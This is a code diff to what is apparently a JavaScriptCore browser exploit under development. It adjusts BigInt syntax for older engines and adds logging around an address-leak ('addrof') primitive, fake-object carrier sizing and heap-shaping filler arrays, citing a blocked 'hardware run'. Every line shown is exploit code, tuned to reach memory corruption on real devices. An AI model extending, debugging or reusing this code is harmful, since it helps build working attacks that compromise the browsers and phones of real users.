@@ -805,7 +805,9 @@ function buildAndStoreGraph() {
   emit("SSV-BUILD", `k=${K}-n=${DRAIN_COUNT}`);
   fillerGraph = new Array(0xfffd);
   let pos = 0;
-  const huge = 1n << 40n;
+  // Parse-safe for older JavaScriptCore: preserve the exact BigInt values.
+  // BigInt capability is still required by establishPrimitive().
+  const huge = BigInt(1) << BigInt(40);
   for (let b = 0; b < FILLER_BIGINTS; ++b)
     fillerGraph[pos++] = huge + BigInt(b);
   for (let o = 0; o < FILLER_OBJECTS; ++o) fillerGraph[pos++] = {};
@@ -1333,8 +1335,17 @@ function beginComposition() {
 
   
   const requiredSourceBytes = fakeChars * 2;
-  const minimumSlots =
-    Math.ceil(requiredSourceBytes / 8);
+  const minimumSlots = Math.ceil(requiredSourceBytes / 8);
+  // V22: capture the exact precondition that blocked the last hardware run.
+  // This is observation only; it does not change exploit memory writes.
+  const carrierCapNow = Math.min(CARRIER_CAP, CARRIER_MAX);
+  emit("BD22-CARRIER-DECISION",
+    "required=" + requiredSourceBytes +
+    "-available=" + CARRIER_BYTES +
+    "-slots=" + CARRIER_SLOTS +
+    "-minimum=" + minimumSlots +
+    "-cap=" + carrierCapNow +
+    "-canGrow=" + (minimumSlots <= carrierCapNow && CARRIER_SLOTS < carrierCapNow));
 
   emit(
     "ADDROF-COVERAGE",
@@ -1353,8 +1364,12 @@ function beginComposition() {
   );
 
   if (!(repeated && distinct && plausible && sourceCovered)) {
-    if (!sourceCovered && growCarrier(minimumSlots))
-      emit("TRAEGER-WACHSEN", `slots=${CARRIER_SLOTS}-bytes=${CARRIER_BYTES}`);
+    if (!sourceCovered) {
+      if (growCarrier(minimumSlots))
+        emit("TRAEGER-WACHSEN", `slots=${CARRIER_SLOTS}-bytes=${CARRIER_BYTES}`);
+      else
+        emit("BD22-CARRIER-GROWTH-BLOCKED", "minimum=" + minimumSlots + "-cap=" + Math.min(CARRIER_CAP, CARRIER_MAX));
+    }
     finishEarlySafeAttempt(
       "ADDROF-FAIL",
       `repeat=${repeated}-distinct=${distinct}` +
